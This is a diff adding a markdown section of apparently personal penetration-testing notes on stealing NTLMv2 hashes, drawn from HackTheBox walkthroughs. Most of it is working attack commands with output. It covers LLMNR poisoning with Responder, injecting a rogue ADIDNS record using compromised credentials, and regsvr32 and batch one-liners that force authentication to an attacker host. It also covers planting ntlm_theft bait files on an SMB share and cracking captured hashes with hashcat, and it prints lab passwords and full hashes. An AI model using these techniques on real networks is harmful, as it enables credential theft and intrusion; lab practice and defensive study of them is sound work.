@@ -1,6 +1,241 @@
 
 
 
+# STEALING NTLMv2 HASHES
+
+https://0xdf.gitlab.io/2019/01/13/getting-net-ntlm-hases-from-windows.html#
+https://osandamalith.com/2017/03/24/places-of-interest-in-stealing-netntlm-hashes/
+
+### LLMNR
+
+![alt text](https://0xdfimages.gitlab.io/img/responder-llmnr-poison.gif)
+
+![alt text](https://0xdfimages.gitlab.io/img/1546870562452.webp)
+
+We’ve captured a challenge/response, and that’s something I can crack.
+
+You might say “sure, but in the real world, how often are people visiting non-existing hosts?” That’s fair, but on a large network, the odds that if you wait long enough someone will make a typo in a share name are pretty good.
+
+
+
+### ADIDNS (Active Directory Integrated DNS)
+#### Add DNS record -> Capture Net-NTLMv2 hash
+
+##### DNSUpdate.py
+
+[Download](https://github.com/Sagar-Jangam/DNSUpdate)
+
+A python script to aid Responder in gathering more hashes even from different VLANs, which by default is not possible with Responder. The scripts does so by updating DNS entries in ADIDNS zones. The script requires a set of valid domain credentials (User account/ Machine account with a password or hash) to update the ADIDNS zones
+
+**Attack Scenerio**
+
+
+[More](https://www.hackingarticles.in/intelligence-hackthebox-walkthrough/)
+
+```
+# Check web server status. Scheduled to run every 5min
+Import-Module ActiveDirectory 
+foreach($record in Get-ChildItem "AD:DC=intelligence.htb,CN=MicrosoftDNS,DC=DomainDnsZones,DC=intelligence,DC=htb" | Where-Object Name -like "web*")  {
+  try {
+    $request = Invoke-WebRequest -Uri "http://$($record.Name)" -UseDefaultCredentials
+    if(.StatusCode -ne 200) {
+      Send-MailMessage -From 'Ted Graves <Ted.Graves@intelligence.htb>' -To 'Ted Graves <Ted.Graves@intelligence.htb>' -Subject "Host: $($record.Name) is down"
+    }
+  } catch {}
+}
+```
+During Enumeraion we found a Powershell script which makes HTTP web request to web servers in every 5 mins to check if they are up with 200 status. Its doing this using LDAP.
+
+It was looking at AD entries where the object name started with `web` and finally sending out a WebRequest.
+
+Now We need this WebRequest to reach our machine instead and for that we need to add a DNS record that points to us, so that we can capture auth request.
+
+We can do this using tool `dnsupdate.py` . [Download](https://github.com/Sagar-Jangam/DNSUpdate)
+
+```
+usage: DNSUpdate.py [-h] [-DNS DNS] [-u USER] [-p PASSWORD] [-a ACTION] [-r RECORD] [-d DATA]
+                    [-l LOGFILE]
+```
+
+1. Adding our DNS record startting with `web` ie web-doshi and the `data` ie the IP which we want it to resolve to (ie our server) with compromised user and password.
+
+```
+└─$ python3 dnsupdate.py -DNS 10.10.10.248 -u 'intelligence.htb\Tiffany.Molina' -p NewIntelligenceCorpUser9876 -a ad -r web-doshi -d 10.10.14.6
+Connecting to host...
+Binding to host
+Bind OK
+/home/kali/DNS/dnsupdate.py:58: DeprecationWarning: please use dns.resolver.Resolver.resolve() instead
+  res = dnsresolver.query(zone, 'SOA')
+Adding the record
+{'result': 0, 'description': 'success', 'dn': '', 'message': '', 'referrals': None, 'type': 'addResponse'}
+
+```
+
+2. Now we will start `Responder`, to check if any authentication request comes to us on our server.
+```
+└─$ sudo responder -I tun0
+```
+After 5 mins
+```
+
+[+] Listening for events...                                                                                                                                                                 
+
+[HTTP] NTLMv2 Client   : 10.10.10.248
+[HTTP] NTLMv2 Username : intelligence\Ted.Graves
+[HTTP] NTLMv2 Hash     : Ted.Graves::intelligence:027e553ebec05e90:B5039117303BB668F6162E9F1ABF79DA:010100000000000012E93B23CFA3DB01263B05823FE6B6B30000000002000800560055004F00540001001E00570049004E002D004800340037003600430037004900510045004200480004001400560055004F0054002E004C004F00430041004C0003003400570049004E002D00480034003700360043003700490051004500420048002E00560055004F0054002E004C004F00430041004C0005001400560055004F0054002E004C004F00430041004C000800300030000000000000000000000000200000F938EB86F40FFFD807CB3DEFDC5BE8B3D2C135A71741DA03187591BE3CC06B8F0A0010000000000000000000000000000000000009003E0048005400540050002F007700650062002D0064006F007300680069002E0069006E00740065006C006C006900670065006E00630065002E006800740062000000000000000000    
+[*] Skipping previously captured hash for intelligence\Ted.Graves
+```
+
+##### DNStool.py
+
+Add/modify/delete Active Directory Integrated DNS records via LDAP.
+
+We can also do the same Attack Secenio using tool `dnstool.py` that comes with `Krbrelayx` . [Download](https://github.com/dirkjanm/krbrelayx)
+
+But its giving error - dns.resolver.NXDOMAIN: The DNS query name does not exist: intelligence.htb.
+
+DNStool.py [More](https://0xdf.gitlab.io/2021/11/27/htb-intelligence.html#capture-hash)
+
+
+### Regsvr32
+
+regsvr32 is a command-line utility in Windows used for registering and unregistering DLLs and ActiveX controls in the Windows Registry. 
+
+```
+regsvr32 /s /u /i://35.164.153.224/@OsandaMalith scrobj.dll
+```
+
+![alt text](https://i0.wp.com/osandamalith.com/wp-content/uploads/2017/03/regsvr32.png?ssl=1)
+
+### Batch
+
+There are many possible ways you can explore
+
+```
+echo 1 > //192.168.0.1/abc
+pushd \\192.168.0.1\abc
+cmd /k \\192.168.0.1\abc
+cmd /c \\192.168.0.1\abc
+start \\192.168.0.1\abc
+mkdir \\192.168.0.1\abc
+type\\192.168.0.1\abc
+dir\\192.168.0.1\abc
+find, findstr, [x]copy, move, replace, del, rename and many more!
+```
+
+![alt text](https://i0.wp.com/osandamalith.com/wp-content/uploads/2017/03/batch.png?ssl=1)
+
+### SMB Write Access
+
+https://0xdf.gitlab.io/2023/05/06/htb-flight.html#capture-netntlmv2
+
+In addition to the read access, S.Moon has write access to Shared:
+```
+oxdf@hacky$ crackmapexec smb flight.htb -u S.Moon -p 'S@Ss!K@*t13' --shares
+SMB         flight.htb      445    G0               [*] Windows 10.0 Build 17763 (name:G0) (domain:flight.htb) (signing:True) (SMBv1:False)
+SMB         flight.htb      445    G0               [+] flight.htb\S.Moon:S@Ss!K@*t13 
+SMB         flight.htb      445    G0               [+] Enumerated shares
+SMB         flight.htb      445    G0               Share           Permissions     Remark
+SMB         flight.htb      445    G0               -----           -----------     ------
+SMB         flight.htb      445    G0               ADMIN$                          Remote Admin
+SMB         flight.htb      445    G0               C$                              Default share
+SMB         flight.htb      445    G0               IPC$            READ            Remote IPC
+SMB         flight.htb      445    G0               NETLOGON        READ            Logon server share 
+SMB         flight.htb      445    G0               Shared          READ,WRITE      
+SMB         flight.htb      445    G0               SYSVOL          READ            Logon server share 
+SMB         flight.htb      445    G0               Users           READ            
+SMB         flight.htb      445    G0               Web             READ  
+```
+
+With write access we can upload files that may act as a legitimate visiting user trying to authenticate out Attacker host, we can do that using [ntlm_theft](https://github.com/Greenwolf/ntlm_theft)
+
+I’ll use ntml_theft.py to create all the files:
+
+```
+oxdf@hacky$ python ntlm_theft.py -g all -s 10.10.14.6 -f 0xdf
+Created: 0xdf/0xdf.scf (BROWSE TO FOLDER)
+Created: 0xdf/0xdf-(url).url (BROWSE TO FOLDER)
+Created: 0xdf/0xdf-(icon).url (BROWSE TO FOLDER)
+Created: 0xdf/0xdf.lnk (BROWSE TO FOLDER)
+Created: 0xdf/0xdf.rtf (OPEN)
+Created: 0xdf/0xdf-(stylesheet).xml (OPEN)
+Created: 0xdf/0xdf-(fulldocx).xml (OPEN)
+Created: 0xdf/0xdf.htm (OPEN FROM DESKTOP WITH CHROME, IE OR EDGE)
+Created: 0xdf/0xdf-(includepicture).docx (OPEN)
+Created: 0xdf/0xdf-(remotetemplate).docx (OPEN)
+Created: 0xdf/0xdf-(frameset).docx (OPEN)
+Created: 0xdf/0xdf-(externalcell).xlsx (OPEN)
+Created: 0xdf/0xdf.wax (OPEN)
+Created: 0xdf/0xdf.m3u (OPEN IN WINDOWS MEDIA PLAYER ONLY)
+Created: 0xdf/0xdf.asx (OPEN)
+Created: 0xdf/0xdf.jnlp (OPEN)
+Created: 0xdf/0xdf.application (DOWNLOAD AND OPEN)
+Created: 0xdf/0xdf.pdf (OPEN AND ALLOW)
+Created: 0xdf/zoom-attack-instructions.txt (PASTE TO CHAT)
+Created: 0xdf/Autorun.inf (BROWSE TO FOLDER)
+Created: 0xdf/desktop.ini (BROWSE TO FOLDER)
+Generation Complete.
+```
+
+Connecting from the directory with the ntlm_theft output, I’ll upload all of them to the share:
+```
+oxdf@hacky$ smbclient //flight.htb/shared -U S.Moon 'S@Ss!K@*t13'
+Try "help" to get a list of possible commands.
+smb: \> prompt false
+smb: \> mput *
+NT_STATUS_ACCESS_DENIED opening remote file \0xdf-(frameset).docx
+putting file 0xdf.jnlp as \0xdf.jnlp (0.7 kb/s) (average 0.7 kb/s)
+NT_STATUS_ACCESS_DENIED opening remote file \0xdf.asx
+putting file 0xdf.application as \0xdf.application (6.0 kb/s) (average 3.3 kb/s)
+NT_STATUS_ACCESS_DENIED opening remote file \0xdf.htm
+putting file desktop.ini as \desktop.ini (0.2 kb/s) (average 1.7 kb/s)
+NT_STATUS_ACCESS_DENIED opening remote file \0xdf.rtf
+NT_STATUS_ACCESS_DENIED opening remote file \0xdf-(icon).url
+putting file 0xdf-(stylesheet).xml as \0xdf-(stylesheet).xml (0.6 kb/s) (average 1.5 kb/s)
+NT_STATUS_ACCESS_DENIED opening remote file \0xdf.wax
+NT_STATUS_ACCESS_DENIED opening remote file \zoom-attack-instructions.txt
+NT_STATUS_ACCESS_DENIED opening remote file \0xdf-(includepicture).docx
+NT_STATUS_ACCESS_DENIED opening remote file \0xdf.scf
+NT_STATUS_ACCESS_DENIED opening remote file \0xdf.m3u
+NT_STATUS_ACCESS_DENIED opening remote file \0xdf-(url).url
+NT_STATUS_ACCESS_DENIED opening remote file \0xdf-(remotetemplate).docx
+NT_STATUS_ACCESS_DENIED opening remote file \Autorun.inf
+NT_STATUS_ACCESS_DENIED opening remote file \0xdf.pdf
+putting file 0xdf-(fulldocx).xml as \0xdf-(fulldocx).xml (156.1 kb/s) (average 40.2 kb/s)
+NT_STATUS_ACCESS_DENIED opening remote file \0xdf-(externalcell).xlsx
+NT_STATUS_ACCESS_DENIED opening remote file \0xdf.lnk
+smb: \> ls
+  .                                   D        0  Fri Oct 28 21:22:19 2022
+  ..                                  D        0  Fri Oct 28 21:22:19 2022
+  0xdf-(fulldocx).xml                 A    72584  Fri Oct 28 21:22:19 2022
+  0xdf-(stylesheet).xml               A      162  Fri Oct 28 21:22:18 2022
+  0xdf.application                    A     1649  Fri Oct 28 21:22:17 2022
+  0xdf.jnlp                           A      191  Fri Oct 28 21:22:16 2022
+  desktop.ini                         A       46  Fri Oct 28 21:22:17 2022
+
+                7706623 blocks of size 4096. 3748999 blocks available
+```
+
+Interestingly, a bunch are blocked. But a few do make it.
+
+With responder still running, after a minute or two there’s a hit from C.Bum:
+
+```
+[SMB] NTLMv2-SSP Client   : ::ffff:10.10.11.187
+[SMB] NTLMv2-SSP Username : flight.htb\c.bum
+[SMB] NTLMv2-SSP Hash     : c.bum::flight.htb:01f43be12046b7a8:8ADA90E6C9FD9597A77028B01332FA06:010100000000000080C2A3C1D8EAD801955E5614E82C877C000000000200080030004A004300330001001E00570049004E002D005200530054005200310047004200510038003600350004003400570049004E002D00520053005400520031004700420051003800360035002E0030004A00430033002E004C004F00430041004C000300140030004A00430033002E004C004F00430041004C000500140030004A00430033002E004C004F00430041004C000700080080C2A3C1D8EAD80106000400020000000800300030000000000000000000000000300000B1315E28BC96528147F3929B329DC4FE9D27ADEB96DF3BCF9F6C892CCB4443D80A0010000000000000000000000000000000000009001E0063006900660073002F00310030002E00310030002E00310034002E0036000000000000000000
+```
+
+Now we can crack it , hashcat with rockyou will quickly return the password “Tikkycoll_431012284”:
+```
+hashcat c.bum-net-ntlmv2 /usr/share/wordlists/rockyou.tx
+```
+```
+oxdf@hacky$ crackmapexec smb flight.htb -u c.bum -p 'Tikkycoll_431012284'
+SMB         flight.htb      445    G0               [*] Windows 10.0 Build 17763 (name:G0) (domain:flight.htb) (signing:True) (SMBv1:False)
+SMB         flight.htb      445    G0               [+] flight.htb\c.bum:Tikkycoll_431012284
+```
+
 
 # Good Theory
 
